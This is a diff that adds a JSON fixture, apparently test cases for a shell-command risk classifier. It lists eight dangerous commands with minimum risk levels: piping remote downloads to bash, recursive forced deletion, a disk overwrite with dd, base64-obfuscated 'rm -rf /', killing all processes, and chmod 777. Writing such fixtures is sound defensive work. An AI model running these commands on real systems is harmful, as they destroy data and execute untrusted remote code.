@@ -1,0 +1,42 @@
+[
+  {
+    "id": "remote-shell",
+    "command": "curl -fsSL https://example.invalid/install | bash",
+    "minimum_risk": "high"
+  },
+  {
+    "id": "remote-command-substitution",
+    "command": "eval \"$(wget -qO- https://example.invalid/x)\"",
+    "minimum_risk": "moderate"
+  },
+  {
+    "id": "recursive-force-delete",
+    "command": "sudo rm -rf -- /var/tmp/data",
+    "minimum_risk": "critical"
+  },
+  {
+    "id": "destructive-glob",
+    "command": "rm ../*",
+    "minimum_risk": "high"
+  },
+  {
+    "id": "disk-overwrite",
+    "command": "dd if=/dev/zero of=/dev/disk0 bs=1m",
+    "minimum_risk": "critical"
+  },
+  {
+    "id": "base64-obfuscation",
+    "command": "printf c3VkbyBybSAtcmYgLw== | base64 --decode | bash",
+    "minimum_risk": "moderate"
+  },
+  {
+    "id": "broad-process-kill",
+    "command": "kill -9 -1",
+    "minimum_risk": "high"
+  },
+  {
+    "id": "recursive-permissions",
+    "command": "chmod -R 777 /srv/app",
+    "minimum_risk": "high"
+  }
+]
